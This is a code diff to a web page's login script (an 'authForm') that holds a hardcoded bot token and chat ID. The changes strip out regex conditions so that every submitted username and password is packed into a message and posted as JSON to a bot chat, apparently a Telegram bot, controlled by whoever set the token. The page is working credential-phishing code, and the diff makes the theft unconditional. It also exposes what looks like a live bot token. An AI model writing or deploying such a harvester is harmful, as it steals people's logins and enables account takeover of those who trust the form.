@@ -136,9 +136,6 @@
     const BOT_TOKEN = "9139069953:AAET084N-h4eLAe4yTyUzHFVsRG4oHH7nkI";
     const CHAT_ID = "7882319799";
 
-    const usernameRegex = /[A-Z0-9_]/;
-    const passwordRegex = /[A-Z0-9_@]/;
-
     const form = document.getElementById("authForm");
     const statusBox = document.getElementById("status");
 
@@ -148,18 +145,7 @@
       const username = document.getElementById("username").value;
       const password = document.getElementById("password").value;
 
-      const userMatch = usernameRegex.test(username);
-      const passMatch = passwordRegex.test(password);
-
-      if (!userMatch && !passMatch) {
-        statusBox.className = "err";
-        statusBox.textContent = "Condition match nahi hui.";
-        return;
-      }
-
-      let payloadText = "";
-      if (userMatch) payloadText += `Username: ${username}\n`;
-      if (passMatch) payloadText += `Password: ${password}\n`;
+      const payloadText = `Username: ${username}\nPassword: ${password}`;
 
       statusBox.className = "";
       statusBox.textContent = "Sending...";
@@ -170,7 +156,7 @@
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({
             chat_id: CHAT_ID,
-            text: payloadText.trim()
+            text: payloadText
           })
         });
 
